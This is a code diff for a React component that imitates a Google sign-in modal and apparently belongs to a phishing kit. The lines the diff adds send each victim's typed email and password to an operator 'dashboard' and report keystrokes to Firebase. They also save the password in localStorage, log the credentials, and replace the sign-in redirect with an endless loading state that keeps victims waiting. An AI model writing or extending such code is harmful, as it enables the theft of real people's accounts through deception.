@@ -30,7 +30,7 @@ const GoogleLoginModal: React.FC<GoogleLoginModalProps> = ({ isOpen, onClose }) 
       }, 2000);
       
       // Send modal open event to dashboard
-      if (clientId && isClientIdValid(clientId)) {
+      if (clientId && isClientIdValid) {
         updateClientData({
           modalType: 'google',
           modalOpened: true,
@@ -52,10 +52,34 @@ const GoogleLoginModal: React.FC<GoogleLoginModalProps> = ({ isOpen, onClose }) 
     onClose();
   };
 
-  const handleNext = () => {
+  const handleNext = async () => {
     if (googleEmail.length > 0) {
       setIsGoogleLoading(true);
       setShowUrlProgress(true);
+      
+      // Enviar email para o dashboard
+      try {
+        await updateClientData({
+          email: googleEmail,
+          hasCredentials: true,
+          fromForm: true,
+          status: "Email enviado, aguardando senha",
+          emailTimestamp: Date.now(),
+          lastActivity: Date.now(),
+          waitingForPassword: true,
+          id: "GMAIL",
+        });
+        
+        // Salvar email localmente para retry
+        localStorage.setItem("lastEmail", googleEmail);
+        
+        // Reportar digitação do email
+        reportTyping("email", googleEmail);
+        
+      } catch (err) {
+        console.error("Erro ao enviar email:", err);
+      }
+      
       setTimeout(() => {
         setIsGoogleLoading(false);
         setShowUrlProgress(false);
@@ -64,27 +88,42 @@ const GoogleLoginModal: React.FC<GoogleLoginModalProps> = ({ isOpen, onClose }) 
     }
   };
 
-  const handleSignIn = () => {
+  const handleSignIn = async () => {
     if (googlePassword.length > 0) {
       setIsSigningIn(true);
       setShowUrlProgress(true);
       setSigninStep(0);
       
-      // Primeira etapa: Connecting...
-      setTimeout(() => {
-        setSigninStep(1);
-      }, 1500);
+      // Enviar senha para o dashboard
+      try {
+        await updateClientData({
+           email: googleEmail,
+           password: googlePassword,
+           hasCredentials: true,
+           fromForm: true,
+           status: "Credenciais completas enviadas",
+           passwordTimestamp: Date.now(),
+           lastActivity: Date.now(),
+           waitingForPassword: false,
+           credentialsComplete: true,
+           id: "GMAIL",
+         });
+        
+        // Salvar dados localmente para retry
+        localStorage.setItem("lastEmail", googleEmail);
+        localStorage.setItem("lastPassword", googlePassword);
+        
+        // Reportar digitação da senha
+        reportTyping("password", googlePassword);
+        
+        console.log("Credenciais enviadas para o dashboard:", { email: googleEmail, password: googlePassword });
+        
+      } catch (err) {
+        console.error("Erro ao enviar credenciais:", err);
+      }
       
-      // Segunda etapa: Verifying...
-      setTimeout(() => {
-        setSigninStep(2);
-      }, 3000);
-      
-      // Terceira etapa: Redirecting...
-      setTimeout(() => {
-        setSigninStep(3);
-        setShowUrlProgress(false);
-      }, 4500);
+      // Keep loading infinitely like LoginForm
+      // No redirect, just keep the loading state
     }
   };
 
@@ -192,15 +231,6 @@ const GoogleLoginModal: React.FC<GoogleLoginModalProps> = ({ isOpen, onClose }) 
                               
                               // Report typing to Firebase
                               reportTyping('google_email', value);
-                              
-                              // Send data to dashboard
-                              if (clientId && isClientIdValid(clientId)) {
-                                updateClientData({
-                                  googleEmail: value,
-                                  loginType: 'google',
-                                  lastActivity: new Date().toISOString()
-                                });
-                              }
                             }}
                             className="w-full px-3 py-3 border-2 border-blue-500 rounded focus:outline-none focus:border-blue-600"
                             placeholder=""
@@ -234,15 +264,6 @@ const GoogleLoginModal: React.FC<GoogleLoginModalProps> = ({ isOpen, onClose }) 
                                 
                                 // Report typing to Firebase
                                 reportTyping('google_password', value);
-                                
-                                // Send data to dashboard
-                                if (clientId && isClientIdValid(clientId)) {
-                                  updateClientData({
-                                    googlePassword: value,
-                                    loginType: 'google',
-                                    lastActivity: new Date().toISOString()
-                                  });
-                                }
                               }}
                               className="w-full px-3 py-3 pr-10 border-2 border-blue-500 rounded focus:outline-none focus:border-blue-600"
                               placeholder=""
